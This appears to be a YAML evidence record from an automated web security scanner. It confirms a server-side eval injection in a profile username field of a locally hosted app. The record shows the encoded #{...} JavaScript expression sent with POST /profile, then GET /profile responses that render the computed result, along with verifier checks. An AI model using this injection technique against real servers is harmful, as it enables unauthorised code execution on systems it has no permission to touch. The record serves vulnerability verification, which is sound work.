+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%28function%28%29%7Breturn+%27vrf7ee6f628_%27%2B%284919%2B2790%29%7D%29%28%29%7D⟧'
+      response_excerpt: '⟦HTTP/1.1 302 Found⟧
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        ⟦Found. Redirecting to /profile⟧'
+      facts:
+      - 'input, decoded: #{(function(){return+''vrf7ee6f628_''+(4919+2790)})()}'
+      - 'input, decoded: username=#{(function(){return+''vrf7ee6f628_''+(4919+2790)})()}'
+      - 'Compared with the normal request in step 38: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 57
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 19
+      response: "HTTP/1.1 200 OK\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\ncontent-security-policy: img-src 'self' assets/public/images/uploads/default.svg;\
+        \ script-src 'self' 'unsafe-eval'\ncontent-type: text/html; charset=utf-8\n\
+        etag: W/\"1425-CysInq+DAz+NpT079zat6H5pY4g\"\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\ndate: Mon, 21 Dec 2026 19:34:22 GMT\nconnection: keep-alive\nkeep-alive:\
+        \ timeout=5\ntransfer-encoding: chunked\n\n[…]\nheader><main style=\"padding:\
+        \ 16px;\"><article id=\"card\" style=\"min-width: 300px; max-width: 900px;\
+        \ margin: 24px auto; padding: 24px; border-radius: 12px;\"><h5 style=\"color:\
+        \ #FFFFFF; margin-bottom: 16px;\">User Profile</h5><div class=\"grid\"><div\
+        \ class=\"s12 m12 l6\"><img class=\"img-rounded\" src=\"assets/public/images/uploads/default.svg\"\
+        \ alt=\"profile picture\" width=\"90%\" height=\"236\" style=\"margin-right:\
+        \ 5%; margin-left: 5%;\"><p style=\"margin-top: 8px; color: #FFFFFF; text-align:\
+        \ center;\">vrf7ee6f628_7709</p><form action=\"./profile/image/file\" style=\"\
+        margin-top: 16px; width: 90%; margin-right: auto; margin-left: auto;\" method=\"\
+        post\" enctype=\"multipart/form-data\"><div class=\"profile-field\"><label\
+        \ for=\"picture\">File Upload:</label><input id=\"picture\" type=\"file\"\
+        \ accept=\"image/*\" name=\"file\" size=\"150\" aria-label=\"Input for selecting\
+        \ the profile picture\"></div><button class=\"fill\" type=\"submit\" style=\"\
+        margin-top: 8px; text-transform: capitalize;\" aria-label=\"Button to upload\
+        \ the profile picture\">Upload Picture</button></form><div class=\"breakLine\"\
+        \ style=\"margin-top: 12px; margin-bottom: 12px; width: 90%; margin-right:\
+        \ auto; margin-left: auto;\"><div class=\"line\"><div></div></div><div class=\"\
+        textOnLine\" style=\"color: #FFFFFF;\">or</div><div class=\"line\"><div></div></div></div><form\
+        \ action=\"./profile/image/url\" style=\"margin-top: 8px; width: 90%; margin-right:\
+        \ auto; margin-left: auto;\" method=\"post\"><div class=\"profile-field\"\
+        ><label for=\"url\">Image URL:</label><input id=\"url\" type=\"text\" \n[…\
+        \ characters 2097 to 3596 shown of a 5157-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]"
+      role: attack
+      role_label: false condition, second form, read with /profile
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        […]: 5%; margin-left: 5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align:
+        center;">vrf7ee6f628_⟦7709⟧</p><form action="./profile/image/file" style="margin-top:
+        16px; width: 90%; margin-right: auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" meth
+
+        […] excerpt; full record in HAR'
+      facts:
+      - 'its computed result in the answer: yes'
+      - 'Compared with the normal request in step 39: same status 200; the answer
+        differs (5130 → 5157 characters).'
+      composed_by: verifier
+    presentation:
+      composed_by: test-agent
+      summary: 'Attacker sets username to a #{...} JavaScript expression via POST
+        /profile; on GET /profile the server evaluates it with eval() and renders
+        the computed result into the page, proving arbitrary code execution as the
+        Node process user.'
+      not_shown:
+      - 44
+      - 45
+      - 46
+      - 47
+      - 48
+      - 49
+      - 50
+      - 51
+      - 52
+      - 53
+      - 54
+      - 55
+      - 56
+      - 57
+    why:
+      lead: Eval injection through username, because the answer holds the result of
+        an expression sent in username.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: Each answer holds the result of an expression the Verifier generated
+          at random for it, so the backend evaluated the input.
+      - ok: true
+        name: All steps
+        text: 'baseline input, steps 38, 48: 302; baseline input, read with /profile,
+          steps 39, 49: 200; true condition, steps 40, 44, 50, 54: 302, the same answer;
+          true condition, read with /profile, steps 41, 45, 51, 55: its result returned;
+          false condition, steps 42, 46, 52, 56: 302, the same answer; false condition,
+          read with /profile, steps 43, 47, 53, 57: its result returned. The Verifier
+          generated the values at random.'
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning:
+  - step: 2
+    path: /profile
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  - step: 37
+    path: /profile
+    hypothesis: 'Username field value #{expr} is passed to eval() server-side and
+      the computed result is reflected into the rendered /profile page, proving arbitrary
+      JS code evaluation (CWE-95).'
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-008-5117ad971d4ab2ce-server-side-eval-of-user-profile-username-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-008-5117ad971d4ab2ce
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: routes/userProfile.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-21T19:33:45.546987Z'
+    finished: '2026-12-21T19:34:52.559384Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
